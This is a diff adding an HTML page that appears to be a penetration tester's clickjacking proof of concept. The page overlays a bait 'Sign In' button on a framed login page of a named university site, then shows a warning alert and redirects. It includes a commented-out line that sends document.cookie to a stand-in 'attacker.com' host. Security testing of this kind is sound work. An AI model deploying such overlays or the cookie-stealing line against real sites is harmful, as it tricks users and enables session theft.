@@ -1,0 +1,63 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Clickjacking Login Test</title>
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+    }
+
+    iframe {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      opacity: 1.0;
+      z-index: 1;
+      border: none;
+      pointer-events: auto;
+    }
+
+    #bait {
+      position: absolute;
+      top: 474px;     /* Moved lower to match "Sign in" */
+      left: 808px;    /* Centered horizontally on the button */
+      padding: 11px 209.5px;
+      background-color: #0ab39c;
+      color: white;
+      font-size: 14px;
+      border: none;
+      border-radius: 0.25rem;
+      cursor: pointer;
+      z-index: 2;
+    }
+
+    #bait:hover {
+      background-color: #0ab39c;
+    }
+  </style>
+</head>
+<body>
+
+  <button id="bait" onclick="triggerXSS()">Sign In</button>
+  <iframe src="https://vaptvolunteer.uol.edu.pk/"></iframe>
+
+  <script>
+    function triggerXSS() {
+      alert('LEAVE THIS PAGE! YOU ARE BEING Clickjacked By jr VAPT Specialist UOL!');
+  
+      // Optional: send data
+      // fetch('http://attacker.com/steal?cookie=' + document.cookie);
+      window.location.href = "https://vaptvolunteer.uol.edu.pk";
+      // Remove bait button to allow real click-through
+      document.getElementById('bait').style.display = 'none';
+    }
+  </script>  
+
+</body>
+</html>
